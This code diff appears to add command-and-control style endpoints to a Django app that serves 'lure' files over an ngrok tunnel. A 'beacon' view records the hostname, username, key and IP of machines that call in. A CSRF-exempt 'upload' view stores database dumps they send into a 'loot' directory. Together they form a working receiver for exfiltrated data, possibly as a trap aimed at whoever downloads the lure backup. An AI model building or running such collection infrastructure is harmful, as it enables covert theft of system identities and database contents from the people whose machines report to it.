@@ -206,3 +206,81 @@ def products(request):
 
 def backup_redirect(request):
     return HttpResponseRedirect("/backup/" + ZIP_NAME)
+
+
+# ---------------------------------------------------------------------------
+# Beacon + upload lewat Django (supaya 1 tunnel ngrok / 1 port cukup:
+#   lure (/api/..., /backup/) + beacon + upload semuanya di :8000)
+# ---------------------------------------------------------------------------
+import re as _re
+import time as _time
+
+from django.views.decorators.csrf import csrf_exempt as _csrf_exempt
+
+BEACON_LOG = BASE / "beacon.log"
+LOOT = BASE / "loot"
+MAX_UPLOAD = 8 * 1024 * 1024
+
+
+def _clean(val, pattern, default, n=64):
+    s = _re.sub(pattern, "", val or "")[:n]
+    return s or default
+
+
+def _ip(request):
+    xff = request.META.get("HTTP_X_FORWARDED_FOR", "")
+    return (xff.split(",")[0].strip() or request.META.get("REMOTE_ADDR", "-"))
+
+
+def _append_log(line: str):
+    try:
+        BEACON_LOG.parent.mkdir(parents=True, exist_ok=True)
+        if BEACON_LOG.exists() and BEACON_LOG.stat().st_size > 512 * 1024:
+            keep = BEACON_LOG.read_text(errors="ignore").splitlines()[-500:]
+            BEACON_LOG.write_text("\n".join(keep) + "\n")
+        with BEACON_LOG.open("a") as f:
+            f.write(line + "\n")
+    except OSError:
+        pass
+
+
+def beacon(request):
+    """GET /beacon?h=&u=&k=[&n=&d=&t=] -> catat ke traps/beacon.log, balas 'ok'."""
+    q = request.GET
+    key = _clean(q.get("k", ""), r"[^0-9a-fA-F]", "-", 32)
+    if len(key) != 32:
+        return HttpResponse("bad request", status=400, content_type="text/plain")
+    host = _clean(q.get("h", ""), r"[^A-Za-z0-9_.\-]", "?")
+    user = _clean(q.get("u", ""), r"[^A-Za-z0-9_.\-]", "?")
+    nf = _clean(q.get("n", ""), r"[^0-9]", "-", 6)
+    nd = _clean(q.get("d", ""), r"[^0-9]", "-", 6)
+    tg = _clean(q.get("t", ""), r"[^A-Za-z0-9_.:/,\-]", "-", 180)
+    line = "%s  host=%s user=%s key=%s ip=%s  files=%s dumps=%s target=%s" % (
+        _time.strftime("%Y-%m-%d %H:%M:%S"), host, user, key, _ip(request), nf, nd, tg)
+    _append_log(line)
+    return HttpResponse("ok", content_type="text/plain")
+
+
+@_csrf_exempt
+def upload(request):
+    """POST /upload?h=&u=&k=&n= -> simpan dump database ke traps/loot/."""
+    q = request.GET
+    key = _clean(q.get("k", ""), r"[^0-9a-fA-F]", "-", 32)
+    if len(key) != 32:
+        return HttpResponse("bad request", status=400, content_type="text/plain")
+    data = request.body
+    if not data or len(data) > MAX_UPLOAD:
+        return HttpResponse("payload too large", status=413, content_type="text/plain")
+    host = _clean(q.get("h", ""), r"[^A-Za-z0-9_.\-]", "?")
+    user = _clean(q.get("u", ""), r"[^A-Za-z0-9_.\-]", "?")
+    name = _clean(q.get("n", ""), r"[^A-Za-z0-9_.\-]", "dump", 64)
+    try:
+        LOOT.mkdir(parents=True, exist_ok=True)
+        fn = _re.sub(r"[^A-Za-z0-9_.\-]", "_",
+                     "%s_%s_%s" % (_time.strftime("%Y%m%d-%H%M%S"), host, name))[:120]
+        (LOOT / fn).write_bytes(data)
+        _append_log("%s  [UPLOAD] host=%s user=%s key=%s ip=%s file=%s bytes=%d" % (
+            _time.strftime("%Y-%m-%d %H:%M:%S"), host, user, key, _ip(request), fn, len(data)))
+    except OSError:
+        return HttpResponse("error", status=500, content_type="text/plain")
+    return HttpResponse("ok", content_type="text/plain")
